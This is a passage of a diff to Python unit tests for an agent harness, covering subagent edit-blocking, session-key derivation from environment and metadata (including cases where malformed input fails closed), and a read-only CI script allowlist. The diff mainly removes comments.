                 self.assertIsNone(rj.impact_edit_block_reason(project=repo, event_name="PreToolUse", tool_name="Edit", session_id=scoped, tool_input=edit_in, is_subagent=True))
-            # Parent retrieved=True satisfies unretrieved child row; both unretrieved stays denied.
             repo2, edit2 = _mk_repo("repo2", "b.py")
             with unittest.mock.patch.dict(os.environ, {**base_env, "ANTIGRAVITY_CONVERSATION_ID": "agy-self-1037", "ANTIGRAVITY_ROOT_CONVERSATION_ID": "agy-self-1037"}, clear=True):
                 self.assertEqual("agy-self-1037", rj._session_key(None))
@@ -1112,7 +1012,6 @@ class AntigravitySupportTests(unittest.TestCase):
                 self.assertIsNotNone(rj.impact_edit_block_reason(project=repo2, event_name="PreToolUse", tool_name="Edit", session_id=scoped, tool_input=edit2, is_subagent=True))
                 rj.record_store_outcome(repo2, "graphify", "used", "q", "b.py", session_id="agy-root-1037")
                 self.assertIsNone(rj.impact_edit_block_reason(project=repo2, event_name="PreToolUse", tool_name="Edit", session_id=scoped, tool_input=edit2, is_subagent=True))
-            # Metadata precedence & malformed/spoofed metadata fail closed without env fallback.
             meta_ok = json.dumps({"conversationId": "agy-child-1037", "rootConversationId": "agy-meta-root"})
             with unittest.mock.patch.dict(os.environ, {**base_env, "ANTIGRAVITY_SOURCE_METADATA": meta_ok, "ANTIGRAVITY_CONVERSATION_ID": "agy-child-1037", "ANTIGRAVITY_ROOT_CONVERSATION_ID": "agy-env-root"}, clear=True):
                 self.assertEqual(rf.scope_session_id("agy-meta-root", "agy-child-1037"), rj._session_key("agy-child-1037"))
@@ -1121,8 +1020,6 @@ class AntigravitySupportTests(unittest.TestCase):
             meta_ctrl = json.dumps({"conversationId": "agy-child-1037", "rootConversationId": "agy-root\n1037"})
             with unittest.mock.patch.dict(os.environ, {**base_env, "ANTIGRAVITY_SOURCE_METADATA": meta_ctrl}, clear=True):
                 self.assertEqual("agy-child-1037", rj._session_key("agy-child-1037"))
-            # #1041 follow-ups: whitespace-only metadata fails closed; fast-exit skips module load;
-            # _mark_awaiting_receipt + record_store_outcome scope cleanly; readonly CI allowlist covers 3 scripts.
             pa = _load("ce_1041_pa", ROOT / "harness" / "hooks" / "_prompt_and_ast.py")
             with unittest.mock.patch.dict(os.environ, {**base_env, "ANTIGRAVITY_SOURCE_METADATA": "   ", "ANTIGRAVITY_CONVERSATION_ID": "agy-child-1037", "ANTIGRAVITY_ROOT_CONVERSATION_ID": "agy-env-root"}, clear=True):
                 self.assertEqual("", pa.antigravity_parent_session_id("agy-child-1037"))
@@ -1148,6 +1045,5 @@ class AntigravitySupportTests(unittest.TestCase):
             self.assertFalse(pa.is_readonly_ci_script_call(ROOT / "scripts/ci/run_test_shard.py", ["--total=6", "--total=6", "--verify-no-stranded-tests"], ROOT))
             self.assertFalse(pa.is_readonly_ci_script_call(ROOT / "scripts/ci/run_test_shard.py", ["--total=9999", "--verify-no-stranded-tests"], ROOT))
             self.assertFalse(pa.is_readonly_ci_script_call(ROOT / "scripts/ci/run_test_shard.py", ["--total=" + "9" * 5000, "--verify-no-stranded-tests"], ROOT))
-
 if __name__ == "__main__":
     unittest.main()
